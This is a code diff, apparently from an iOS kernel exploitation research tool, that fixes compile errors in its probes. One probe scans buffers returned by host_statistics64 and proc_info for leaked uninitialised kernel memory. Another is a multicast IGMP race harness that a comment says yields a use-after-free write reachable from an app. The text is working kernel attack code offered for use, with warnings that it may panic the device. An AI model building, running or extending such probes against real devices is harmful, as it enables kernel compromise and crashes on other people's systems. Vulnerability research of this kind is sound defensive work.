@@ -2939,7 +2939,7 @@ static void uninit_leak_probe(void)
         memset(buf, 0xCC, sizeof(buf));
         mach_msg_type_number_t cnt = 2048;
         kern_return_t kr = host_statistics64(host, (host_flavor_t)fl,
-                                             (host_info64_data_t)buf, &cnt);
+                                             (integer_t *)buf, &cnt);
         if (kr == KERN_SUCCESS && cnt > 0) {
             snprintf(tag, sizeof(tag), "hoststats64.fl%d", fl);
             uninit_scan(buf, (size_t)cnt * 4, tag);
@@ -2969,6 +2969,11 @@ static void uninit_leak_probe(void)
     }
     // proc_info: PROC_INFO_CALL_PIDINFO x flavors on self pid
     {
+        extern int proc_info(int callnum, int pid, uint64_t arg,
+                             void *buffer, int buffersize);
+#ifndef PROC_INFO_CALL_PIDINFO
+#define PROC_INFO_CALL_PIDINFO 2
+#endif
         int pid = getpid();
         for (int fl = 1; fl <= 40; fl++) {
             memset(buf, 0xCC, sizeof(buf));
@@ -2978,17 +2983,6 @@ static void uninit_leak_probe(void)
                 snprintf(tag, sizeof(tag), "procinfo.fl%d", fl);
                 uninit_scan(buf, (size_t)n, tag);
             }
-        }
-    }
-    // mach_zone_info flavors
-    for (int fl = 1; fl <= 8; fl++) {
-        memset(buf, 0xCC, sizeof(buf));
-        mach_msg_type_number_t cnt = 2048;
-        kern_return_t kr = mach_zone_info(host, (mach_zone_name_t)fl,
-            (mach_zone_info_t)buf, &cnt);
-        if (kr == KERN_SUCCESS && cnt > 0) {
-            snprintf(tag, sizeof(tag), "zoneinfo.fl%d", fl);
-            uninit_scan(buf, (size_t)cnt * 4, tag);
         }
     }
     // sysctl sweep: kern.* numeric leaves often carry uninit padding
@@ -3344,6 +3338,25 @@ static void ipctab_probe(void)
 // IP_MSFILTER walks read stale nodes, drop/leave races give UAF write
 // via RB rotation. App-reachable via plain multicast setsockopts.
 // Research: HiItsMe2117 ios26-kernel-research. May panic.
+// iOS SDK lacks group_filter/MCAST_MSFILTER - define BSD layout manually
+#ifndef MCAST_MSFILTER
+#define MCAST_MSFILTER 74
+#endif
+#ifndef MCAST_INCLUDE
+#define MCAST_INCLUDE 0
+#define MCAST_EXCLUDE 1
+#endif
+#ifndef HAVE_GROUP_FILTER
+struct av_group_filter {
+    uint32_t gf_interface;
+    struct sockaddr_storage gf_group;
+    uint32_t gf_fmode;
+    uint32_t gf_numsrc;
+    struct sockaddr_storage gf_slist[1];
+};
+#define group_filter av_group_filter
+#endif
+
 #define IGMAP_NSOCK 24
 #define IGMAP_NSRC 32
 static volatile int igmp_stop;
@@ -3355,7 +3368,7 @@ typedef struct {
     struct in_addr srcs[IGMAP_NSRC];
 } igmp_ctx_t;
 
-static void igmp_churn(void *arg)
+static void *igmp_churn(void *arg)
 {
     igmp_ctx_t *cx = (igmp_ctx_t *)arg;
     struct ip_mreq m;
@@ -3399,6 +3412,7 @@ static void igmp_churn(void *arg)
                        &m, sizeof(m));
         sched_yield();
     }
+    return NULL;
 }
 
 static void *igmp_reader(void *arg)
